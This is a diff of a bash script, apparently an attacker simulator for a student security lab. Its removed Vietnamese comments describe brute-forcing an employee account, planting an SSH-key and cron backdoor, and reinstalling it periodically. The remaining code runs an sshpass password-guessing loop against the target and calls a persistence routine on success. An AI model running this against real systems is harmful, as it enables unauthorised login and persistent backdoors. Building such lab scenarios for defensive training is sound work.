@@ -1,6 +1,4 @@
 #!/bin/bash
-# Tan cong: brute-force emp<EMPID>, do trung -> cai cam persistence (SSH key backdoor + cron),
-# va DINH KY cai lai -> sinh vien phai CHAN IP moi dut han. Alice bi do that bai (gay nhieu).
 TARGET=target
 VICTIM=empEMPID
 GOODPW=Password123
@@ -19,20 +17,16 @@ install_persistence() {
     2>/dev/null
 }
 
-# Cho sshd cua target san sang
 for i in $(seq 1 60); do
   timeout 3 bash -c "echo > /dev/tcp/${TARGET}/22" 2>/dev/null && break
   sleep 2
 done
 
-# Vong lap tan cong
 while true; do
-  # Tao nhieu "Failed password" tren alice
   for pw in $FAILPW_LIST; do
     sshpass -p "$pw" ssh $SSH_OPTS alice@${TARGET} true 2>/dev/null
     sleep 1
   done
-  # Do trung emp<EMPID> -> dang nhap thanh cong + cai cam persistence
   if sshpass -p "$GOODPW" ssh $SSH_OPTS ${VICTIM}@${TARGET} true 2>/dev/null; then
     install_persistence
   fi
